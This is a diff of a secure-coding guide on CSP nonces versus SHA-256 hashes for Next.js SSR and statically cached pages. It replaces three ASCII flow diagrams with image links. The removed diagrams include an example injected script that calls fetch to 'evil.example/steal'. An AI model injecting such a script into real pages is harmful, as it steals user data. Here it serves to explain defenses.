@@ -27,33 +27,7 @@ Understanding why requires looking at what a **nonce** and a **hash** actually v
 
 In a dynamic SSR request, the attacker prepares their payload *before* the request happens, while the server generates the nonce *during* the request inside trusted code:
 
-```text
-[Attacker payload stored earlier]
-  <script>fetch("https://evil.example/steal")</script>
-  (Attacker cannot predict the random nonce generated later)
-
-        │
-        ▼
-[1] Request arrives at server middleware (e.g. proxy.ts)
-    ├─ Generate 128-bit random nonce = "R9k2xP7q=="
-    ├─ Overwrite incoming x-nonce header (prevents header spoofing)
-    └─ Set response header:
-       Content-Security-Policy: script-src 'nonce-R9k2xP7q==' 'strict-dynamic'
-
-        │
-        ▼
-[2] Next.js SSR renders HTML
-    ├─ Framework scripts get the server nonce:
-    │    <script nonce="R9k2xP7q==" src="/_next/static/main.js"></script>
-    └─ Untrusted HTML injected by a bug has NO matching nonce:
-         <script>fetch("https://evil.example/steal")</script>
-
-        │
-        ▼
-[3] Browser verifies
-    ├─ Nonce matches "R9k2xP7q=="  ──▶ runs
-    └─ Missing or wrong nonce      ──▶ blocked
-```
+![SSR with per-request CSP nonce flow](diagram:csp-ssr-nonce-flow)
 
 The attacker never has access to the server's in-memory `nonce` variable, so they cannot stamp their own script tag.
 
@@ -63,24 +37,7 @@ It is tempting to keep SSG fast by outputting a fixed placeholder like `nonce="_
 
 Look at what happens if an XSS bug ever sneaks into that HTML:
 
-```text
-[Origin / CDN cached HTML contains an injected script]
-  <script nonce="__NONCE__" src="/_next/static/main.js"></script>
-  <script nonce="__NONCE__">fetch("https://evil.example/steal")</script>
-
-        │
-        ▼
-[Edge Worker runs HTMLRewriter]
-  ├─ Generates random nonce = "Z8m1vQ3w=="
-  └─ Cannot tell which <script> came from Next.js vs an attacker,
-     so it replaces BOTH placeholders:
-     <script nonce="Z8m1vQ3w==" src="/_next/static/main.js"></script>
-     <script nonce="Z8m1vQ3w==">fetch("https://evil.example/steal")</script>  <-- SIGNED!
-
-        │
-        ▼
-[Browser verifies] Both match "Z8m1vQ3w=="  ──▶ XSS SUCCEEDS
-```
+![Edge Worker nonce placeholder replacement trap turning the CDN into a signing oracle](diagram:csp-edge-placeholder-trap)
 
 > [!WARNING] Why placeholder rewriting fails
 > A post-cache Worker that replaces a known placeholder (or blindly stamps every `<script>` tag) turns the CDN into a signing oracle for attackers. If the page can ever contain dynamic or external input, do not use this pattern.
@@ -89,17 +46,7 @@ Look at what happens if an XSS bug ever sneaks into that HTML:
 
 For static pages cached at the CDN edge, use a SHA-256 hash of each legitimate inline script instead of a nonce:
 
-```text
-[Build time — no user requests, no untrusted runtime input]
-  1. Static HTML includes: <script>window.__BOOT__=1;</script>
-  2. Build computes: sha256("window.__BOOT__=1;") = "a7f3...k9Q="
-  3. CDN serves the cached HTML with a fixed header:
-     Content-Security-Policy: script-src 'sha256-a7f3...k9Q=' 'strict-dynamic'
-
-[Runtime in browser]
-  1. Legitimate script hashes to "a7f3...k9Q="  ──▶ runs (and loads bundles via strict-dynamic)
-  2. Injected script hashes to something else   ──▶ blocked
-```
+![SSG with hash-based Strict CSP flow at build time and browser runtime](diagram:csp-ssg-hash-flow)
 
 Even though the header hash is public, an attacker cannot create a different script that produces the same SHA-256 digest.
 
